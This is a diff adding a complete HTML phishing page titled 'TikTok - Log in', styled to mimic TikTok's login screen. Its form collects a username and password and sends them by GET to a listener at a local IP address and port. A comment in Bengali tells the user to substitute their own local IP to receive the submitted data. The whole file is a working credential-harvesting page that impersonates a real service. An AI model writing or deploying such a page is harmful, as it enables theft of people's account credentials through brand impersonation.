@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>TikTok - Log in</title>
+    <style>
+        body { background: #000; color: #fff; font-family: Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-box { background: #16181c; padding: 40px; border-radius: 8px; width: 300px; text-align: center; box-shadow: 0 0 20px rgba(255, 255, 255, 0.1); }
+        input { width: 100%; padding: 12px; margin: 10px 0; border: 1px solid #333; background: #2f3336; color: #fff; border-radius: 4px; box-sizing: border-box; }
+        button { width: 100%; padding: 12px; background: #fe2c55; color: #fff; border: none; border-radius: 4px; cursor: pointer; font-weight: bold; font-size: 16px; }
+        button:hover { background: #e0244b; }
+        h2 { margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <h2>TikTok</h2>
+        <!-- Form data পাঠানোর জন্য আপনার লোকাল আইপি ব্যবহার করুন -->
+        <form action="http://192.168.0.124:8080/" method="GET">
+            <input type="text" name="username" placeholder="Username/Phone/Email" required>
+            <input type="password" name="password" placeholder="Password" required>
+            <button type="submit">Log in</button>
+        </form>
+    </div>
+</body>
+</html>
